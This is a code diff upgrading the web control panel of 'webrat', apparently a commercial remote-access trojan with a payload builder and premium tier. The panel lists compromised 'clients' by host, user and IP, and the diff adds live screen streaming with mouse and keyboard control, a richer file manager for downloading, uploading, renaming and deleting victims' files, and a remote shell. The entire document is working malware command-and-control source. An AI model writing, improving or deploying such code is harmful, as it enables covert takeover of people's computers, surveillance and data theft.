@@ -12,9 +12,9 @@ td a{color:#e8e8e8;text-decoration:none}
 .sh-in input{flex:1}
 .fm-path{display:flex;gap:8px;margin-bottom:10px}
 .fm-path input{flex:1}
-.shot{max-width:100%;border:1px solid #1e1e1e;border-radius:8px;display:block}
+.shot{width:100%;height:100%;object-fit:contain;display:block;cursor:crosshair}
 #stage:fullscreen{background:#000;display:flex;align-items:center;justify-content:center}
-#stage:fullscreen .shot{max-height:100vh;border:0;border-radius:0}
+#stage:fullscreen .shot{max-height:100vh}
 `;
 
 const head = (title) => `<!doctype html><html lang="ru"><head><meta charset="utf-8">
@@ -41,11 +41,23 @@ function authPage(mode, error) {
 function sidebar(user, active) {
   const item = (key, label, href, count) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}${count !== undefined ? `<i>${count}</i>` : ''}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v0.3</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v0.4</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
 </nav><div class="side-foot">${esc(user.login)}<br>премиум: ${user.premium ? 'активен' : 'нет'}</div></aside>`;
+}
+
+function clientSidebar(user, c, tab) {
+  const item = (key, label, href) =>
+    `<a class="nav-item${tab === key ? ' active' : ''}" href="${href}">${label}</a>`;
+  const href = `/app/client/${encodeURIComponent(c.id)}`;
+  return `<aside><div class="logo">${esc(c.host)}<span>${c.status === 'on' ? 'online' : 'offline'}</span></div><nav>
+<a class="nav-item back" href="/app"><span class="arrow">←</span>back</a>
+${item('rd', 'экран', href)}
+${item('fm', 'файлы', href + '?tab=fm')}
+${item('sh', 'shell', href + '?tab=sh')}
+</nav><div class="side-foot">${esc(user.login)}<br>${esc(c.ip)}</div></aside>`;
 }
 
 function paywall() {
@@ -86,10 +98,6 @@ async function kill(id) {
   await fetch('/api/clients/' + encodeURIComponent(id) + '/kill', { method: 'POST' });
   location.reload();
 }
-setInterval(async () => {
-  const r = await fetch('/api/clients').catch(() => null);
-  if (r && r.ok) location.reload();
-}, 15000);
 </script></body></html>`;
 }
 
@@ -167,33 +175,69 @@ function settingsPage(user, error, ok) {
 </div></main></div>${user.premium ? '' : paywall()}</body></html>`;
 }
 
-function clientPage(user, c, tab) {
-  const tabs = `<div class="tabs">
-<a class="tab${tab === 'rd' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}">экран</a>
-<a class="tab${tab === 'fm' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}?tab=fm">файлы</a>
-<a class="tab${tab === 'sh' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}?tab=sh">shell</a></div>`;
+// ---- иконки файлов ----
 
+const CAT = [
+  [['exe', 'msi', 'bat', 'cmd', 'com', 'scr', 'ps1', 'sh', 'vbs'], '#4da3ff', 'EXE'],
+  [['zip', 'rar', '7z', 'tar', 'gz', 'bz2', 'xz', 'iso', 'cab'], '#c084fc', 'ZIP'],
+  [['png', 'jpg', 'jpeg', 'gif', 'bmp', 'webp', 'svg', 'ico', 'tif', 'tiff', 'psd'], '#4ade80', 'IMG'],
+  [['mp4', 'mkv', 'avi', 'mov', 'wmv', 'webm', 'flv', 'mpg', 'mpeg', 'm4v'], '#f472b6', 'VID'],
+  [['mp3', 'wav', 'flac', 'ogg', 'm4a', 'aac', 'wma', 'opus'], '#fb923c', 'SND'],
+  [['js', 'ts', 'jsx', 'tsx', 'json', 'html', 'css', 'scss', 'go', 'py', 'c', 'cpp', 'h', 'hpp', 'java', 'php', 'rs', 'cs', 'sql', 'xml', 'yml', 'yaml', 'toml'], '#38bdf8', 'SRC'],
+  [['pdf'], '#ef4444', 'PDF'],
+  [['doc', 'docx', 'rtf', 'odt', 'pages'], '#60a5fa', 'DOC'],
+  [['xls', 'xlsx', 'csv', 'ods'], '#34d399', 'XLS'],
+  [['ppt', 'pptx', 'odp'], '#fb7185', 'PPT'],
+  [['txt', 'log', 'md', 'ini', 'cfg', 'conf', 'reg', 'env'], '#94a3b8', 'TXT'],
+  [['dll', 'sys', 'ocx', 'drv', 'lib', 'so'], '#8b98a6', 'DLL']
+];
+
+function fmIcon(name, dir) {
+  if (dir) {
+    return '<svg viewBox="0 0 16 16" class="fm-svg" style="color:#c8a53c"><path d="M1.4 3.3h4.4l1.4 1.9h7.4v7.6H1.4z" fill="currentColor"/></svg>';
+  }
+  const i = name.lastIndexOf('.');
+  const ext = i > 0 ? name.slice(i + 1).toLowerCase() : '';
+  let color = '#7a7a7a';
+  let label = 'FILE';
+  if (!ext) label = 'BIN';
+  for (const [exts, col, lab] of CAT) {
+    if (exts.includes(ext)) { color = col; label = lab; break; }
+  }
+  return '<svg viewBox="0 0 16 16" class="fm-svg" style="color:' + color + '">'
+    + '<rect x="1.6" y="1.2" width="12.8" height="13.6" rx="2" fill="currentColor"/>'
+    + '<text x="8" y="11.2" text-anchor="middle" font-size="5.6" font-family="JetBrains Mono,monospace" font-weight="700" fill="#08090a">' + label + '</text></svg>';
+}
+
+function clientPage(user, c, tab) {
   const rd = `<div class="rd-bar">
 <button class="btn pri" id="play">старт</button>
 <select id="q"><option value="2">эконом</option><option value="1">нативно</option></select>
 <span class="pill" id="fps">0 fps</span>
 <button class="btn" id="full">полный экран</button></div>
-<div class="rd" id="stage"><img class="shot" id="scr" alt="" style="display:none;cursor:crosshair">
+<div class="rd" id="stage"><img class="shot" id="scr" alt="" style="display:none">
 <div class="rd-ph" id="ph">нажми «старт»<br><span>${esc(c.os)} · ${esc(c.ip)}</span></div></div>
 <input id="keys" class="search" style="width:100%;margin-top:10px" placeholder="клик по экрану — мышь, правый клик — правый клик, фокус в это поле — клавиатура">`;
 
-  const fm = `<div class="fm-path"><input id="path" value="C:\\Users" placeholder="C:\\"><button class="btn" id="up">вверх</button><button class="btn" id="go">перейти</button></div>
-<div class="fm-path"><input id="file" type="file" multiple><button class="btn pri" id="send">загрузить</button></div>
-<div id="list" class="out">загрузка…</div>`;
+  const fm = `<div class="fm-path"><button class="btn" id="up">↑</button><input id="path" value="C:\\Users" placeholder="C:\\"><button class="btn" id="go">перейти</button></div>
+<div class="fm-bar">
+  <button class="btn" id="newdir">новая папка</button>
+  <label class="btn" for="file">выбрать файлы</label>
+  <input id="file" type="file" multiple hidden>
+  <button class="btn pri" id="send">загрузить</button>
+  <button class="btn" id="refresh">обновить</button>
+</div>
+<div id="list" class="fm-list">загрузка…</div>
+<div id="menu" class="ctx" hidden></div>`;
 
   const sh = `<div class="sh" id="out">готов</div>
 <div class="sh-in"><input id="cmd" placeholder="whoami"><button class="btn pri" id="run">выполнить</button></div>`;
 
-  return head(c.host) + `<body><div class="app">${sidebar(user, 'clients')}<main>
-<header class="top"><a class="btn" href="/app">назад</a>
+  return head(c.host) + `<body><div class="app">${clientSidebar(user, c, tab)}<main>
+<header class="top">
 <span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${esc(c.host)}</span>
 <span class="pill">${esc(c.user)}</span><span class="pill">${esc(c.ip)}</span><span class="pill">${esc(c.tag || '—')}</span></header>
-<div class="content">${tabs}${tab === 'fm' ? fm : tab === 'sh' ? sh : rd}</div></main></div>${user.premium ? '' : paywall()}
+<div class="content">${tab === 'fm' ? fm : tab === 'sh' ? sh : rd}</div></main></div>${user.premium ? '' : paywall()}
 <script>
 const ID = ${JSON.stringify(c.id)};
 const online = ${c.status === 'on'};
@@ -222,44 +266,44 @@ const scr = document.getElementById('scr');
 const ph = document.getElementById('ph');
 const fpsEl = document.getElementById('fps');
 const playBtn = document.getElementById('play');
+const q = document.getElementById('q');
 const keys = document.getElementById('keys');
-let live = false, frames = 0, t0 = 0, obj = null;
+let live = false, statT = null;
 
-async function loop() {
-  if (!live) return;
-  try {
-    const r = await fetch(api('/frame') + '?t=' + Date.now(), { cache: 'no-store' });
-    if (r.status === 200) {
-      const blob = await r.blob();
-      if (obj) URL.revokeObjectURL(obj);
-      obj = URL.createObjectURL(blob);
-      scr.src = obj;
-      scr.style.display = 'block';
-      ph.style.display = 'none';
-      frames++;
-    }
-  } catch {}
-  setTimeout(loop, 120);
+function setLive(on) {
+  if (on === live) return;
+  live = on;
+  playBtn.textContent = on ? 'стоп' : 'старт';
+  playBtn.classList.toggle('pri', !on);
+  if (on) {
+    ph.style.display = 'none';
+    scr.style.display = 'block';
+    scr.src = api('/mjpeg?scale=' + q.value + '&t=' + Date.now());
+    statT = setInterval(async () => {
+      const r = await fetch(api('/stats')).then((x) => x.json()).catch(() => null);
+      if (r) fpsEl.textContent = (r.fps || 0) + ' fps';
+    }, 1000);
+  } else {
+    clearInterval(statT);
+    scr.removeAttribute('src');
+    scr.style.display = 'none';
+    ph.style.display = '';
+    fpsEl.textContent = '0 fps';
+    fetch(api('/stream'), {
+      method: 'POST',
+      headers: { 'content-type': 'application/json' },
+      body: JSON.stringify({ on: false })
+    }).catch(() => {});
+  }
 }
 
-setInterval(() => {
-  const now = performance.now();
-  if (t0) fpsEl.textContent = Math.round(frames * 1000 / (now - t0)) + ' fps';
-  frames = 0;
-  t0 = now;
-}, 1000);
+playBtn.onclick = () => setLive(!live);
 
-playBtn.onclick = async () => {
-  live = !live;
-  playBtn.textContent = live ? 'стоп' : 'старт';
-  playBtn.classList.toggle('pri', !live);
-  await fetch(api('/stream'), {
-    method: 'POST',
-    headers: { 'content-type': 'application/json' },
-    body: JSON.stringify({ on: live, scale: Number(document.getElementById('q').value) })
-  }).catch(() => {});
-  if (live) { frames = 0; t0 = performance.now(); loop(); }
-  else fpsEl.textContent = '0 fps';
+q.onchange = () => { if (live) { setLive(false); setTimeout(() => setLive(true), 150); } };
+
+scr.onerror = () => {
+  if (!live) return;
+  setTimeout(() => { if (live) scr.src = api('/mjpeg?scale=' + q.value + '&t=' + Date.now()); }, 600);
 };
 
 scr.onclick = (e) => {
@@ -312,56 +356,153 @@ shInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` 
 ${tab === 'fm' ? `
 const pathIn = document.getElementById('path');
 const list = document.getElementById('list');
+const menu = document.getElementById('menu');
+let cur = pathIn.value;
+let sel = null;
 
+const trimSlash = (s) => s.replace(/[\\\\/]+$/, '');
 function join(base, name) {
-  if (name === '..') return base.replace(/[\\\\/][^\\\\/]+$/, '') || 'C:\\\\';
-  return base.replace(/[\\\\/]+$/, '') + '/' + name;
+  if (name === '..') return base.replace(/[\\\\/][^\\\\/]*$/, '') || 'C:\\\\';
+  return trimSlash(base) + '\\\\' + name;
+}
+const full = (name) => join(cur, name);
+const kb = (n) => n < 1024 ? n + ' б' : n < 1048576 ? Math.round(n / 1024) + ' кб' : (n / 1048576).toFixed(1) + ' мб';
+
+function closeMenu() { menu.hidden = true; }
+
+function openMenu(x, y, it) {
+  menu.innerHTML = '';
+  const add = (label, fn, dg) => {
+    const b = document.createElement('button');
+    b.className = 'ctx-i' + (dg ? ' dg' : '');
+    b.textContent = label;
+    b.onclick = (e) => { e.stopPropagation(); closeMenu(); fn(); };
+    menu.appendChild(b);
+  };
+  if (it) {
+    if (it.dir) add('открыть', () => load(full(it.name)));
+    else add('скачать', () => { location.href = api('/file?path=' + encodeURIComponent(full(it.name))); });
+    add('переименовать', () => rename(it));
+    add('копировать путь', () => navigator.clipboard.writeText(full(it.name)).catch(() => {}));
+    if (!it.dir) add('свойства', () => alert(it.name + '\\n' + kb(it.size) + '\\n' + new Date(it.mtime).toLocaleString()));
+    add('удалить', () => del(it), true);
+  } else {
+    add('новая папка', newDir);
+    add('обновить', () => load(cur));
+    add('вверх', () => load(join(cur, '..')));
+  }
+  menu.hidden = false;
+  menu.style.left = Math.min(x, innerWidth - menu.offsetWidth - 8) + 'px';
+  menu.style.top = Math.min(y, innerHeight - menu.offsetHeight - 8) + 'px';
+}
+
+async function rename(it) {
+  const n = prompt('новое имя', it.name);
+  if (!n || n === it.name) return;
+  const j = await cmd('mv', full(it.name), join(cur, n));
+  if (!j.ok) alert(j.data || 'ошибка');
+  load(cur);
+}
+
+async function del(it) {
+  if (!confirm('удалить «' + it.name + '»?')) return;
+  const j = await cmd('rm', full(it.name));
+  if (!j.ok) alert(j.data || 'ошибка');
+  load(cur);
+}
+
+async function newDir() {
+  const n = prompt('имя папки', 'новая папка');
+  if (!n) return;
+  const j = await cmd('mkdir', full(n));
+  if (!j.ok) alert(j.data || 'ошибка');
+  load(cur);
 }
 
 async function load(p) {
+  cur = p;
   pathIn.value = p;
+  sel = null;
   list.textContent = 'загрузка…';
   const r = await fetch(api('/files?path=' + encodeURIComponent(p)));
   const j = await r.json().catch(() => ({ ok: false, error: 'ошибка сети' }));
-  if (!j.ok) { list.textContent = j.error || 'не удалось прочитать'; return; }
   list.innerHTML = '';
+  if (!j.ok) { list.textContent = j.error || 'не удалось прочитать'; return; }
 
-  const up = document.createElement('div');
-  up.className = 'crumb';
-  up.innerHTML = '<a href="#">..</a>';
-  up.onclick = (e) => { e.preventDefault(); load(join(p, '..')); };
-  list.appendChild(up);
+  if (j.items.length === 0) {
+    const e = document.createElement('div');
+    e.className = 'fm-empty';
+    e.textContent = 'папка пуста';
+    list.appendChild(e);
+  }
 
   for (const it of j.items) {
     const row = document.createElement('div');
-    row.style.cssText = 'display:flex;gap:10px;align-items:center;padding:3px 0';
-    const a = document.createElement('a');
-    a.href = '#';
-    a.textContent = (it.dir ? '[ ] ' : '    ') + it.name;
-    a.onclick = (e) => {
-      e.preventDefault();
-      if (it.dir) load(join(p, it.name));
-      else location.href = api('/file?path=' + encodeURIComponent(join(p, it.name)));
+    row.className = 'fm-row';
+    row.dataset.dir = it.dir ? '1' : '0';
+
+    const ico = document.createElement('span');
+    ico.className = 'fm-ico';
+    ico.innerHTML = fmIconJs(it.name, it.dir);
+
+    const nm = document.createElement('span');
+    nm.className = 'fm-name';
+    nm.textContent = it.name;
+
+    const sz = document.createElement('span');
+    sz.className = 'fm-size';
+    sz.textContent = it.dir ? '' : kb(it.size);
+
+    const tm = document.createElement('span');
+    tm.className = 'fm-time';
+    tm.textContent = new Date(it.mtime).toLocaleDateString();
+
+    row.append(ico, nm, sz, tm);
+
+    row.onclick = () => {
+      if (sel) sel.classList.remove('sel');
+      sel = row;
+      row.classList.add('sel');
     };
-    const size = document.createElement('span');
-    size.style.cssText = 'color:#666;font-size:11px';
-    size.textContent = it.dir ? 'dir' : Math.round(it.size / 1024) + ' kb';
-    row.append(a, size);
+    row.ondblclick = () => {
+      if (it.dir) load(full(it.name));
+      else location.href = api('/file?path=' + encodeURIComponent(full(it.name)));
+    };
+    row.oncontextmenu = (e) => {
+      e.preventDefault();
+      row.click();
+      openMenu(e.clientX, e.clientY, it);
+    };
+
     list.appendChild(row);
   }
 }
 
-document.getElementById('go').onclick = () => load(pathIn.value);
-document.getElementById('up').onclick = () => load(join(pathIn.value, '..'));
-
-document.getElementById('send').onclick = async () => {
-  for (const f of document.getElementById('file').files) {
-    await fetch(api('/file?path=' + encodeURIComponent(join(pathIn.value, f.name))), { method: 'POST', body: f });
-  }
-  load(pathIn.value);
+list.oncontextmenu = (e) => {
+  if (e.target.closest('.fm-row')) return;
+  e.preventDefault();
+  openMenu(e.clientX, e.clientY, null);
 };
 
-load(pathIn.value);` : ''}
+document.addEventListener('click', (e) => { if (!menu.contains(e.target)) closeMenu(); });
+document.addEventListener('keydown', (e) => { if (e.key === 'Escape') closeMenu(); });
+
+document.getElementById('go').onclick = () => load(pathIn.value);
+document.getElementById('up').onclick = () => load(join(cur, '..'));
+document.getElementById('refresh').onclick = () => load(cur);
+document.getElementById('newdir').onclick = newDir;
+pathIn.onkeydown = (e) => { if (e.key === 'Enter') load(pathIn.value); };
+
+document.getElementById('send').onclick = async () => {
+  const files = document.getElementById('file').files;
+  if (!files.length) return alert('файлы не выбраны');
+  for (const f of files) {
+    await fetch(api('/file?path=' + encodeURIComponent(join(cur, f.name))), { method: 'POST', body: f });
+  }
+  load(cur);
+};
+
+load(cur);` : ''}
 </script></body></html>`;
 }
 
